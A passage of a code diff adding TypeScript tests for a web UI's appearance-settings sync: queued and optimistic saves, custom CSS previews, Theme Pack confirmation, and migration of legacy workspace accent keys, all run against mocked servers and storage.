+  const [legacyRes1, legacyRes2] = await Promise.all([legacyConfirmP1, legacyAccentP2]);
+  assert.equal(legacyRes1.ok, true);
+  assert.equal(legacyRes1.localOnly, true);
+  assert.equal(legacyRes2.ok, true);
+  assert.equal(legacyRes2.localOnly, true);
+  assert.equal(r45State.config.accent, 'cyan');
+  assert.equal(r45State.config.customCss, r45Css);
+  assert.equal(r45State.config.customCssEnabled, true);
+  assert.equal(r45State.pendingSync, true);
+  assert.equal(readCachedAppearanceState(r45Storage).config.customCss, r45Css);
+  assert.equal(readCachedAppearanceState(r45Storage).config.accent, 'cyan');
+
+  // R46-01: FIFO queue preserves both optimistic partial edits and non-optimistic saves behind an in-flight PUT
+  const runR46Scenario = async (
+    initialCfg: AppearanceConfig,
+    failStatusesByCall: Record<number, number>,
+    enqueueWhilePut1InFlight: (h: AppearanceSyncHost) => Promise<Array<{ ok: boolean; localOnly?: boolean; error?: string }>>
+  ) => {
+    const scState = { config: cloneAppearanceConfig(initialCfg), pendingSync: false, synced: true };
+    let scServer = cloneAppearanceConfig(initialCfg);
+    const scBacking = new Map<string, string>();
+    const scStorage: Pick<Storage, 'getItem' | 'setItem'> = {
+      getItem: (k) => scBacking.get(k) ?? null,
+      setItem: (k, v) => {
+        scBacking.set(k, v);
+      },
+    };
+    writeCachedAppearanceConfig(initialCfg, scStorage, { pendingSync: false });
+    const scPayloads: AppearanceConfig[] = [];
+    let scCallIdx = 0;
+    let scActive = 0;
+    let scMaxConcurrent = 0;
+    let scEnteredPut1: (() => void) | null = null;
+    let scReleasePut1: (() => void) | null = null;
+    const scPut1Started = new Promise<void>((resolve) => {
+      scEnteredPut1 = resolve;
+    });
+    const scHost: AppearanceSyncHost = {
+      coordinator: new AppearanceSyncCoordinator(),
+      getAppearance: async () => ({
+        config: cloneAppearanceConfig(scServer),
+        updatedAt: '2026-12-13T09:00:00Z',
+        isDefault: false,
+      }),
+      saveAppearance: async (next) => {
+        scCallIdx += 1;
+        const idx = scCallIdx;
+        scActive += 1;
+        scMaxConcurrent = Math.max(scMaxConcurrent, scActive);
+        scPayloads.push(cloneAppearanceConfig(next));
+        try {
+          if (idx === 1) {
+            scEnteredPut1?.();
+            await new Promise<void>((resolve) => {
+              scReleasePut1 = resolve;
+            });
+          }
+          const failStatus = failStatusesByCall[idx];
+          if (failStatus !== undefined) {
+            throw new ApiError(`err ${failStatus}`, failStatus);
+          }
+          scServer = cloneAppearanceConfig(next);
+          return { config: cloneAppearanceConfig(scServer), updatedAt: '2026-12-13T09:00:01Z', isDefault: false };
+        } finally {
+          scActive -= 1;
+        }
+      },
+      readLocalState: () => readCachedAppearanceState(scStorage),
+      getCurrentState: () => ({ config: scState.config, pendingSync: scState.pendingSync }),
+      commitOptimistic: (next) => {
+        scState.config = cloneAppearanceConfig(next);
+        scState.pendingSync = true;
+        writeCachedAppearanceConfig(next, scStorage, { pendingSync: true });
+      },
+      commitSynced: (next) => {
+        scState.config = cloneAppearanceConfig(next);
+        scState.pendingSync = false;
+        scState.synced = true;
+        writeCachedAppearanceConfig(next, scStorage, { pendingSync: false });
+      },
+      commitLocalFallback: (next) => {
+        scState.config = cloneAppearanceConfig(next);
+        scState.pendingSync = true;
+        scState.synced = false;
+        writeCachedAppearanceConfig(next, scStorage, { pendingSync: true });
+      },
+      markUnsynced: (preservePending = false) => {
+        if (preservePending) scState.pendingSync = true;
+        scState.synced = false;
+      },
+      onUnauthorized: () => {},
+      getErrorStatus: (err) => (err instanceof ApiError ? err.status : null),
+    };
+
+    const p1 = executeAppearanceSave(scHost, (base) => ({ ...base, preset: 'paper' }));
+    await scPut1Started;
+    const followPromise = enqueueWhilePut1InFlight(scHost);
+    scReleasePut1!();
+    const [res1, followResults] = await Promise.all([p1, followPromise]);
+    return {
+      res1,
+      followResults,
+      payloads: scPayloads,
+      server: scServer,
+      state: scState,
+      cached: readCachedAppearanceState(scStorage),
+      maxConcurrent: scMaxConcurrent,
+    };
+  };
+
+  // R46-01 Case 1: safe-mode pause paper -> select rose -> click "disable custom CSS" (optimistic: false)
+  // All 3 edits MUST execute in FIFO order and converge to paper + rose + disabled CSS
+  const safeInitCfg = {
+    ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+    customCss: '.broken { opacity: 0; }',
+    customCssEnabled: true,
+    customTokens: { radius: '20px' },
+  };
+  const r46Case1 = await runR46Scenario(safeInitCfg, {}, (h) => {
+    const pRose = executeAppearanceSave(h, (base) => ({ ...base, accent: 'rose' }));
+    const pDisable = executeAppearanceSave(
+      h,
+      (base) => ({ ...base, customCssEnabled: false, customTokens: {} }),
+      { optimistic: false }
+    );
+    return Promise.all([pRose, pDisable]);
+  });
+  assert.equal(r46Case1.maxConcurrent, 1);
+  assert.equal(r46Case1.res1.ok, true);
+  assert.equal(r46Case1.followResults[0].ok, true);
+  assert.equal(r46Case1.followResults[1].ok, true);
+  assert.equal(r46Case1.payloads.length, 3);
+  assert.equal(r46Case1.server.preset, 'paper');
+  assert.equal(r46Case1.server.accent, 'rose');
+  assert.equal(r46Case1.server.customCssEnabled, false);
+  assert.deepEqual(r46Case1.server.customTokens, {});
+  assert.equal(r46Case1.state.config.accent, 'rose');
+  assert.equal(r46Case1.state.pendingSync, false);
+  assert.equal(r46Case1.cached.config.accent, 'rose');
+  assert.equal(r46Case1.cached.config.customCssEnabled, false);
+
+  // R46-01 Case 2a: pause paper -> select rose -> confirm CSS (500) ->
+  // confirm fails & rolls back CSS, while paper + rose stays synced on server & cache
+  const r46Case2a = await runR46Scenario(DEFAULT_APPEARANCE_CONFIG, { 3: 500 }, (h) => {
+    const pRose = executeAppearanceSave(h, (base) => ({ ...base, accent: 'rose' }));
+    const pConfirm = executeAppearanceSave(
+      h,
+      (base) => ({ ...base, customCss: r45Css, customCssEnabled: true }),
+      { optimistic: false }
+    );
+    return Promise.all([pRose, pConfirm]);
+  });
+  assert.equal(r46Case2a.res1.ok, true);
+  assert.equal(r46Case2a.followResults[0].ok, true);
+  assert.equal(r46Case2a.followResults[1].ok, false);
+  assert.equal(r46Case2a.server.preset, 'paper');
+  assert.equal(r46Case2a.server.accent, 'rose');
+  assert.equal(r46Case2a.server.customCssEnabled, false);
+  assert.equal(r46Case2a.state.config.accent, 'rose');
+  assert.equal(r46Case2a.state.config.customCssEnabled, false);
+  assert.equal(r46Case2a.cached.config.accent, 'rose');
+  assert.equal(r46Case2a.cached.pendingSync, false);
+
+  // R46-01 Case 2b: pause paper -> select rose (500) -> confirm CSS (500) ->
+  // failed CSS is NOT persisted, while rose remains locally staged with pendingSync=true
+  const r46Case2b = await runR46Scenario(DEFAULT_APPEARANCE_CONFIG, { 2: 500, 3: 500 }, (h) => {
+    const pRose = executeAppearanceSave(h, (base) => ({ ...base, accent: 'rose' }));
+    const pConfirm = executeAppearanceSave(
+      h,
+      (base) => ({ ...base, customCss: r45Css, customCssEnabled: true }),
+      { optimistic: false }
+    );
+    return Promise.all([pRose, pConfirm]);
+  });
+  assert.equal(r46Case2b.followResults[0].ok, false);
+  assert.equal(r46Case2b.followResults[1].ok, false);
+  assert.equal(r46Case2b.state.config.preset, 'paper');
+  assert.equal(r46Case2b.state.config.accent, 'rose');
+  assert.equal(r46Case2b.state.config.customCssEnabled, false);
+  assert.equal(r46Case2b.state.pendingSync, true);
+  assert.equal(r46Case2b.state.synced, false);
+  assert.equal(r46Case2b.cached.config.accent, 'rose');
+  assert.equal(r46Case2b.cached.config.customCssEnabled, false);
+  assert.equal(r46Case2b.cached.pendingSync, true);
+
+  // R46-01 Case 3a: pause paper -> confirm CSS (non-opt) -> THEN select rose (opt) (all 200) ->
+  // confirm CSS MUST NOT be cancelled; final state has paper + rose + new CSS
+  const r46Case3a = await runR46Scenario(DEFAULT_APPEARANCE_CONFIG, {}, (h) => {
+    const pConfirm = executeAppearanceSave(
+      h,
+      (base) => ({ ...base, customCss: r45Css, customCssEnabled: true }),
+      { optimistic: false }
+    );
+    const pRose = executeAppearanceSave(h, (base) => ({ ...base, accent: 'rose' }));
+    return Promise.all([pConfirm, pRose]);
+  });
+  assert.equal(r46Case3a.res1.ok, true);
+  assert.equal(r46Case3a.followResults[0].ok, true);
+  assert.equal(r46Case3a.followResults[1].ok, true);
+  assert.equal(r46Case3a.payloads.length, 3);
+  assert.equal(r46Case3a.payloads[1].customCss, r45Css);
+  assert.equal(r46Case3a.payloads[2].customCss, r45Css);
+  assert.equal(r46Case3a.payloads[2].accent, 'rose');
+  assert.equal(r46Case3a.server.preset, 'paper');
+  assert.equal(r46Case3a.server.accent, 'rose');
+  assert.equal(r46Case3a.server.customCss, r45Css);
+  assert.equal(r46Case3a.server.customCssEnabled, true);
+  assert.equal(r46Case3a.cached.pendingSync, false);
+
+  // R46-01 Case 3b: pause paper (200) -> confirm CSS (500) -> THEN select rose (200) ->
+  // confirm CSS reports failure and rolls back CSS, while rose still saves onto paper without failed CSS
+  const r46Case3b = await runR46Scenario(DEFAULT_APPEARANCE_CONFIG, { 2: 500 }, (h) => {
+    const pConfirm = executeAppearanceSave(
+      h,
+      (base) => ({ ...base, customCss: r45Css, customCssEnabled: true }),
+      { optimistic: false }
+    );
+    const pRose = executeAppearanceSave(h, (base) => ({ ...base, accent: 'rose' }));
+    return Promise.all([pConfirm, pRose]);
+  });
+  assert.equal(r46Case3b.res1.ok, true);
+  assert.equal(r46Case3b.followResults[0].ok, false);
+  assert.equal(r46Case3b.followResults[1].ok, true);
+  assert.equal(r46Case3b.server.preset, 'paper');
+  assert.equal(r46Case3b.server.accent, 'rose');
+  assert.equal(r46Case3b.server.customCss, '');
+  assert.equal(r46Case3b.server.customCssEnabled, false);
+  assert.equal(r46Case3b.cached.config.accent, 'rose');
+  assert.equal(r46Case3b.cached.config.customCssEnabled, false);
+  assert.equal(r46Case3b.cached.pendingSync, false);
+
+  // R47-01: Editing CSS during an unconfirmed Theme Pack preview MUST preserve replaceAll=true
+  // so confirming saves paper + rose + 23px radius + updated 7px CSS instead of dropping pack fields
+  const r47PackCfg: AppearanceConfig = {
+    ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+    preset: 'paper',
+    accent: 'rose',
+    customTokens: { radius: '23px' },
+    customCss: '.agy-composer { outline: 2px solid red; }',
+    customCssEnabled: true,
+  };
+  const r47Preview1 = createNextCssPreviewState({
+    id: 1,
+    current: null,
+    confirming: false,
+    safeThemeMode: false,
+    nextConfig: r47PackCfg,
+    successLabel: '已导入并应用主题包',
+    replaceAll: true,
+    nowMs: 1_000,
+  });
+  assert.ok(r47Preview1);
+  assert.equal(r47Preview1.replaceAll, true);
+  assert.equal(r47Preview1.deadlineMs, 11_000);
+
+  // Reopen workbench (reads activeAppearanceConfig = r47Preview1.config), edit only CSS 2px -> 7px
+  const r47EditedCfg = cloneAppearanceConfig(r47Preview1.config);
+  r47EditedCfg.customCss = '.agy-composer { outline: 7px solid red; }';
+  r47EditedCfg.customCssEnabled = true;
+  const r47Preview2 = createNextCssPreviewState({
+    id: 2,
+    current: r47Preview1,
+    confirming: false,
+    safeThemeMode: false,
+    nextConfig: r47EditedCfg,
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+    nowMs: 3_000,
+  });
+  assert.ok(r47Preview2);
+  assert.equal(r47Preview2.replaceAll, true);
+  assert.equal(r47Preview2.deadlineMs, 13_000);
+
+  const r47ConfirmInput = buildCssPreviewConfirmSaveInput(r47Preview2);
+  assert.equal(typeof r47ConfirmInput, 'object');
+  const r47Resolved = resolveAppearanceSaveInput(r47ConfirmInput, DEFAULT_APPEARANCE_CONFIG);
+  assert.equal(r47Resolved.preset, 'paper');
+  assert.equal(r47Resolved.accent, 'rose');
+  assert.equal(r47Resolved.customTokens.radius, '23px');
+  assert.equal(r47Resolved.customCss, '.agy-composer { outline: 7px solid red; }');
+  assert.equal(r47Resolved.customCssEnabled, true);
+
+  // Persist through executeAppearanceSave and verify server/state/cache all keep full Theme Pack + updated CSS
+  const r47PersistState = {
+    config: cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+    pendingSync: false,
+    synced: true,
+  };
+  let r47ServerCfg = cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG);
+  const r47Backing = new Map<string, string>();
+  const r47Storage: Pick<Storage, 'getItem' | 'setItem'> = {
+    getItem: (k) => r47Backing.get(k) ?? null,
+    setItem: (k, v) => {
+      r47Backing.set(k, v);
+    },
+  };
+  const r47SaveRes = await executeAppearanceSave(
+    {
+      ...r45Host,
+      coordinator: new AppearanceSyncCoordinator(),
+      saveAppearance: async (next) => {
+        r47ServerCfg = cloneAppearanceConfig(next);
+        return { config: cloneAppearanceConfig(r47ServerCfg), updatedAt: '2026-12-13T12:00:00Z', isDefault: false };
+      },
+      readLocalState: () => readCachedAppearanceState(r47Storage),
+      getCurrentState: () => ({ config: r47PersistState.config, pendingSync: r47PersistState.pendingSync }),
+      commitSynced: (next) => {
+        r47PersistState.config = cloneAppearanceConfig(next);
+        r47PersistState.pendingSync = false;
+        r47PersistState.synced = true;
+        writeCachedAppearanceConfig(next, r47Storage, { pendingSync: false });
+      },
+    },
+    r47ConfirmInput,
+    { optimistic: false }
+  );
+  assert.equal(r47SaveRes.ok, true);
+  assert.equal(r47ServerCfg.preset, 'paper');
+  assert.equal(r47ServerCfg.accent, 'rose');
+  assert.equal(r47ServerCfg.customTokens.radius, '23px');
+  assert.equal(r47ServerCfg.customCss, '.agy-composer { outline: 7px solid red; }');
+  assert.equal(readCachedAppearanceState(r47Storage).config.customTokens.radius, '23px');
+
+  // Normal CSS edit (without active Theme Pack preview) still emits field-level updater preserving base preset/accent
+  const r47NormalCssPreview = createNextCssPreviewState({
+    id: 3,
+    current: null,
+    confirming: false,
+    safeThemeMode: false,
+    nextConfig: { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), customCss: r45Css, customCssEnabled: true },
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+  });
+  assert.ok(r47NormalCssPreview);
+  assert.equal(r47NormalCssPreview.replaceAll, false);
+  const r47NormalInput = buildCssPreviewConfirmSaveInput(r47NormalCssPreview);
+  assert.equal(typeof r47NormalInput, 'function');
+  const r47Merged = resolveAppearanceSaveInput(r47NormalInput, {
+    ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+    preset: 'terminal',
+    accent: 'emerald',
+  });
+  assert.equal(r47Merged.preset, 'terminal');
+  assert.equal(r47Merged.accent, 'emerald');
+  assert.equal(r47Merged.customCss, r45Css);
+
+  // R47-02: Starting a second preview while a confirm PUT is in flight MUST be rejected (returns null),
+  // and once confirm settles (success exits safe mode, failure restores safe mode) a new preview starts cleanly
+  const r47SafePreview = createNextCssPreviewState({
+    id: 10,
+    current: null,
+    confirming: false,
+    safeThemeMode: true,
+    nextConfig: { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), customCss: r45Css, customCssEnabled: true },
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+    nowMs: 5_000,
+  });
+  assert.ok(r47SafePreview);
+  assert.equal(r47SafePreview.restoreSafeMode, true);
+  // While confirm PUT is in flight (confirming=true), overlapping preview #2 is refused
+  const blockedOverlap = createNextCssPreviewState({
+    id: 11,
+    current: r47SafePreview,
+    confirming: true,
+    safeThemeMode: false,
+    nextConfig: { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), customCss: '.agy-composer { outline: 9px solid red; }', customCssEnabled: true },
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+    nowMs: 6_000,
+  });
+  assert.equal(blockedOverlap, null);
+  // After confirm PUT succeeds (safeThemeMode exited & current cleared), next preview has restoreSafeMode=false
+  const afterConfirmSuccess = createNextCssPreviewState({
+    id: 12,
+    current: null,
+    confirming: false,
+    safeThemeMode: false,
+    nextConfig: { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), customCss: '.agy-composer { outline: 9px solid red; }', customCssEnabled: true },
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+    nowMs: 7_000,
+  });
+  assert.ok(afterConfirmSuccess);
+  assert.equal(afterConfirmSuccess.restoreSafeMode, false);
+  // After confirm PUT fails (safeThemeMode restored & current cleared), next preview has restoreSafeMode=true
+  const afterConfirmFailure = createNextCssPreviewState({
+    id: 13,
+    current: null,
+    confirming: false,
+    safeThemeMode: true,
+    nextConfig: { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), customCss: '.agy-composer { outline: 9px solid red; }', customCssEnabled: true },
+    successLabel: '已保存并启用自定义 CSS',
+    replaceAll: false,
+    nowMs: 8_000,
+  });
+  assert.ok(afterConfirmFailure);
+  assert.equal(afterConfirmFailure.restoreSafeMode, true);
+
+  // 5. Optimistic 0ms state update + coalescing rapid clicks (only 1 PUT in flight at a time, latest wins)
+  const optimisticLog: string[] = [];
+  const putLog: string[] = [];
+  let releaseFirstPut: (() => void) | null = null;
+  let firstPutEntered: (() => void) | null = null;
+  const firstPutStarted = new Promise<void>((resolve) => {
+    firstPutEntered = resolve;
+  });
+  let putIdx = 0;
+  const rapidHost: AppearanceSyncHost = {
+    ...host,
+    coordinator: new AppearanceSyncCoordinator(),
+    commitOptimistic: (next) => {
+      state.config = next;
+      state.pendingSync = true;
+      optimisticLog.push(`${next.preset}:${next.accent}`);
+    },
+    saveAppearance: async (next) => {
+      putIdx += 1;
+      putLog.push(`${next.preset}:${next.accent}`);
+      if (putIdx === 1) {
+        firstPutEntered?.();
+        await new Promise<void>((resolve) => {
+          releaseFirstPut = resolve;
+        });
+      }
+      serverCfg = cloneAppearanceConfig(next);
+      return { config: cloneAppearanceConfig(next), updatedAt: '2026-12-12T15:00:00Z', isDefault: false };
+    },
+  };
+  const cfg1 = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'paper' as const, accent: 'indigo' as const };
+  const cfg2 = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'terminal' as const, accent: 'amber' as const };
+  const cfg3 = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'aura' as const, accent: 'emerald' as const };
+
+  const p1 = executeAppearanceSave(rapidHost, cfg1);
+  await firstPutStarted;
+  // Immediate optimistic update before first PUT resolves
+  assert.equal(state.config.preset, 'paper');
+  const p2 = executeAppearanceSave(rapidHost, cfg2);
+  const p3 = executeAppearanceSave(rapidHost, cfg3);
+  // Rapid clicks reflect immediately in UI without waiting for PUT 1, and only 1 PUT is in flight
+  assert.equal(state.config.preset, 'aura');
+  assert.equal(state.config.accent, 'emerald');
+  assert.deepEqual(optimisticLog, ['paper:indigo', 'terminal:amber', 'aura:emerald']);
+  assert.deepEqual(putLog, ['paper:indigo']);
+  // Overlap GET skipped during in-flight write
+  assert.equal(rapidHost.coordinator.beginRefresh(), null);
+
+  releaseFirstPut!();
+  const [r1, r2, r3] = await Promise.all([p1, p2, p3]);
+  assert.equal(r1.ok, true);
+  assert.equal(r2.ok, true);
+  assert.equal(r3.ok, true);
+  // Intermediate cfg2 was coalesced; server converged directly to latest cfg3 in 2 sequential PUTs
+  assert.deepEqual(putLog, ['paper:indigo', 'aura:emerald']);
+  assert.equal(serverCfg.preset, 'aura');
+  assert.equal(serverCfg.accent, 'emerald');
+  assert.equal(state.config.preset, 'aura');
+  assert.equal(state.pendingSync, false);
+
+  // R50-01: Legacy workspace-name auto-migration MUST wait until current login's GET /api/appearance sync succeeds
+  // so stale localStorage cache never overwrites newer server appearance settings on disk.
+  const r50TmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-webui-r5001-'));
+  try {
+    const r50FilePath = path.join(r50TmpDir, APPEARANCE_FILE_NAME);
+    const repoWs = { id: 'ws-repo-111111111111', name: 'repo', path: 'D:/Projects/repo' };
+    const r50Workspaces = [repoWs];
+    const r50Css = '.agy-topbar { letter-spacing: 1px; }';
+
+    const createR50Harness = (
+      initialLocal: AppearanceConfig,
+      options: {
+        holdGet?: boolean;
+        holdFirstPut?: boolean;
+        failGetStatus?: number | null;
+        failPutStatus?: number | null;
+        existingStorage?: Pick<Storage, 'getItem' | 'setItem'>;
+      } = {}
+    ) => {
+      const backingMap = new Map<string, string>();
+      const localStore: Pick<Storage, 'getItem' | 'setItem'> = options.existingStorage ?? {
+        getItem: (k) => backingMap.get(k) ?? null,
+        setItem: (k, v) => {
+          backingMap.set(k, v);
+        },
+      };
+      if (!options.existingStorage) {
+        writeCachedAppearanceConfig(initialLocal, localStore, { pendingSync: false });
+      }
+      const initialCached = readCachedAppearanceState(localStore);
+      const hState = {
+        config: cloneAppearanceConfig(initialCached.config),
+        pendingSync: initialCached.pendingSync,
+        synced: false,
+        syncSeq: 0,
+      };
+      let putCount = 0;
+      const putPayloads: AppearanceConfig[] = [];
+      let failPutStatus: number | null = options.failPutStatus ?? null;
+      let lastMigratedSig = '';
+      let releaseGet: (() => void) | null = null;
+      let markGetStarted: (() => void) | null = null;
+      const getStarted = new Promise<void>((resolve) => {
+        markGetStarted = resolve;
+      });
+      const getGate = options.holdGet
+        ? new Promise<void>((resolve) => {
+            releaseGet = resolve;
+          })
+        : Promise.resolve();
+      let releaseFirstPut: (() => void) | null = null;
+      let markFirstPutStarted: (() => void) | null = null;
+      const firstPutStarted = new Promise<void>((resolve) => {
+        markFirstPutStarted = resolve;
+      });
+      const firstPutGate = options.holdFirstPut
+        ? new Promise<void>((resolve) => {
+            releaseFirstPut = resolve;
+          })
+        : Promise.resolve();
+
+      const syncHost: AppearanceSyncHost = {
+        coordinator: new AppearanceSyncCoordinator(),
+        getAppearance: async () => {
+          markGetStarted?.();
+          await getGate;
+          if (options.failGetStatus) {
+            throw new ApiError(`err ${options.failGetStatus}`, options.failGetStatus);
+          }
+          const latest = new AppearanceStore({ filePath: r50FilePath }).getAppearance();
+          return {
+            config: cloneAppearanceConfig(latest.config),
+            updatedAt: latest.updatedAt,
+            isDefault: latest.isDefault,
+          };
+        },
+        saveAppearance: async (next) => {
+          putCount += 1;
+          putPayloads.push(cloneAppearanceConfig(next));
+          if (putCount === 1) {
+            markFirstPutStarted?.();
+            await firstPutGate;
+          }
+          if (failPutStatus !== null) {
+            throw new ApiError(`err ${failPutStatus}`, failPutStatus);
+          }
+          const saved = await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(next);
+          return {
+            config: cloneAppearanceConfig(saved.config),
+            updatedAt: saved.updatedAt,
+            isDefault: saved.isDefault,
+          };
+        },
+        readLocalState: () => readCachedAppearanceState(localStore),
+        getCurrentState: () => ({ config: hState.config, pendingSync: hState.pendingSync }),
+        commitOptimistic: (next) => {
+          hState.config = cloneAppearanceConfig(next);
+          hState.pendingSync = true;
+          writeCachedAppearanceConfig(next, localStore, { pendingSync: true });
+        },
+        commitSynced: (next) => {
+          hState.config = cloneAppearanceConfig(next);
+          hState.pendingSync = false;
+          hState.synced = true;
+          hState.syncSeq += 1;
+          writeCachedAppearanceConfig(next, localStore, { pendingSync: false });
+        },
+        commitLocalFallback: (next) => {
+          hState.config = cloneAppearanceConfig(next);
+          hState.pendingSync = true;
+          hState.synced = false;
+          writeCachedAppearanceConfig(next, localStore, { pendingSync: true });
+        },
+        markUnsynced: (preservePending = false) => {
+          if (preservePending) hState.pendingSync = true;
+          hState.synced = false;
+        },
+        onUnauthorized: () => {},
+        getErrorStatus: (err) => (err instanceof ApiError ? err.status : null),
+      };
+
+      const maybeAutoMigrate = async () => {
+        if (
+          !shouldAutoMigrateLegacyWorkspaceAccents({
+            authenticated: true,
+            appearanceSynced: hState.synced,
+            workspaces: r50Workspaces,
+            workspaceAccents: hState.config.workspaceAccents,
+            hasPendingCssPreview: false,
+            confirmingCssPreview: false,
+          })
+        ) {
+          return false;
+        }
+        const sig = `${hState.syncSeq}:${JSON.stringify(Object.keys(hState.config.workspaceAccents).sort())}`;
+        if (lastMigratedSig === sig) return false;
+        lastMigratedSig = sig;
+        await executeAppearanceSave(
+          syncHost,
+          (base) => {
+            const nextMig = migrateLegacyWorkspaceAccents(base.workspaceAccents, r50Workspaces);
+            return nextMig.changed ? { ...base, workspaceAccents: nextMig.workspaceAccents } : base;
+          },
+          { optimistic: false, allowLocalFallback: false }
+        );
+        return true;
+      };
+
+      return {
+        hState,
+        localStore,
+        syncHost,
+        getStarted,
+        releaseGet: () => releaseGet?.(),
+        firstPutStarted,
+        releaseFirstPut: () => releaseFirstPut?.(),
+        setFailPutStatus: (status: number | null) => {
+          failPutStatus = status;
+        },
+        getPutCount: () => putCount,
+        getPutPayloads: () => putPayloads,
+        maybeAutoMigrate,
+      };
+    };
+
+    const staleLocalCfg: AppearanceConfig = {
+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'classic',
+      accent: 'indigo',
+      customCss: '',
+      customCssEnabled: false,
+      workspaceAccents: { repo: 'rose' },
+    };
+
+    // Case 1: Workspaces arrive BEFORE delayed GET /api/appearance -> zero PUT, server paper/emerald + CSS + ID binding intact
+    const serverStore1 = new AppearanceStore({ filePath: r50FilePath });
+    await serverStore1.saveAppearance({
+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'paper',
+      accent: 'emerald',
+      customCss: r50Css,
+      customCssEnabled: true,
+      workspaceAccents: { [repoWs.id]: 'amber' },
+    });
+    const h1 = createR50Harness(staleLocalCfg, { holdGet: true });
+    const refreshP1 = executeAppearanceRefresh(h1.syncHost);
+    await h1.getStarted;
+    assert.equal(h1.hState.synced, false);
+    assert.equal(await h1.maybeAutoMigrate(), false, 'Must not migrate before GET /api/appearance completes');
+    assert.equal(h1.getPutCount(), 0);
+    h1.releaseGet();
+    await refreshP1;
+    assert.equal(h1.hState.synced, true);
+    assert.equal(await h1.maybeAutoMigrate(), false, 'Already ID-keyed server config requires no migration PUT');
+    assert.equal(h1.getPutCount(), 0);
+    const reloaded1 = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(reloaded1.preset, 'paper');
+    assert.equal(reloaded1.accent, 'emerald');
+    assert.equal(reloaded1.customCss, r50Css);
+    assert.equal(reloaded1.customCssEnabled, true);
+    assert.deepEqual(reloaded1.workspaceAccents, { [repoWs.id]: 'amber' });
+
+    // Case 2a: GET /api/appearance returns BEFORE workspaces with server-side legacy basename -> migrates onto latest server config
+    const serverStore2a = new AppearanceStore({ filePath: r50FilePath });
+    await serverStore2a.saveAppearance({
+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'paper',
+      accent: 'emerald',
+      customCss: r50Css,
+      customCssEnabled: true,
+      workspaceAccents: { repo: 'rose' },
+    });
+    const h2a = createR50Harness(staleLocalCfg);
+    await executeAppearanceRefresh(h2a.syncHost);
+    assert.equal(h2a.hState.synced, true);
+    assert.equal(await h2a.maybeAutoMigrate(), true);
+    assert.equal(h2a.getPutCount(), 1);
+    const reloaded2a = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(reloaded2a.preset, 'paper');
+    assert.equal(reloaded2a.accent, 'emerald');
+    assert.equal(reloaded2a.customCss, r50Css);
+    assert.equal(reloaded2a.customCssEnabled, true);
+    assert.deepEqual(reloaded2a.workspaceAccents, { [repoWs.id]: 'rose' });
+
+    // Case 2b: Server holds BOTH explicit ID binding and stale legacy key -> migration removes legacy key without clobbering ID binding
+    const serverStore2b = new AppearanceStore({ filePath: r50FilePath });
+    await serverStore2b.saveAppearance({
+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'paper',
+      accent: 'emerald',
+      customCss: r50Css,
+      customCssEnabled: true,
+      workspaceAccents: { repo: 'rose', [repoWs.id]: 'amber' },
+    });
+    const h2b = createR50Harness(staleLocalCfg);
+    await executeAppearanceRefresh(h2b.syncHost);
+    assert.equal(await h2b.maybeAutoMigrate(), true);
+    assert.equal(h2b.getPutCount(), 1);
+    const reloaded2b = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(reloaded2b.preset, 'paper');
+    assert.equal(reloaded2b.accent, 'emerald');
+    assert.equal(reloaded2b.customCss, r50Css);
+    assert.equal(reloaded2b.customCssEnabled, true);
+    assert.deepEqual(reloaded2b.workspaceAccents, { [repoWs.id]: 'amber' });
+
+    // Case 3: GET /api/appearance fails (500 / 404) -> defers auto-migration (0 PUTs), preserves compatible display & server disk state
+    for (const errStatus of [500, 404]) {
+      const hErr = createR50Harness(staleLocalCfg, { failGetStatus: errStatus });
+      await executeAppearanceRefresh(hErr.syncHost);
+      assert.equal(hErr.hState.synced, false);
+      assert.equal(await hErr.maybeAutoMigrate(), false);
+      assert.equal(hErr.getPutCount(), 0);
+      assert.equal(resolveEffectiveAccent(hErr.hState.config, repoWs, r50Workspaces), 'rose');
+    }
+    const reloadedAfterErr = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(reloadedAfterErr.preset, 'paper');
+    assert.equal(reloadedAfterErr.accent, 'emerald');
+    assert.equal(reloadedAfterErr.customCss, r50Css);
+    assert.equal(reloadedAfterErr.customCssEnabled, true);
+    assert.deepEqual(reloadedAfterErr.workspaceAccents, { [repoWs.id]: 'amber' });
+
+    // P2-01 (20261214_03): Failed auto-migration PUT (500 / 404) MUST NOT mark localStorage pendingSync=true
+    // or overwrite newer appearance settings saved on another device after page reload or visibilitychange foreground sync.
+    const legacyServerCfg: AppearanceConfig = {
+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'classic',
+      accent: 'indigo',
+      customCss: '',
+      customCssEnabled: false,
+      workspaceAccents: { repo: 'rose' },
+    };
+    const otherDeviceCfg: AppearanceConfig = {
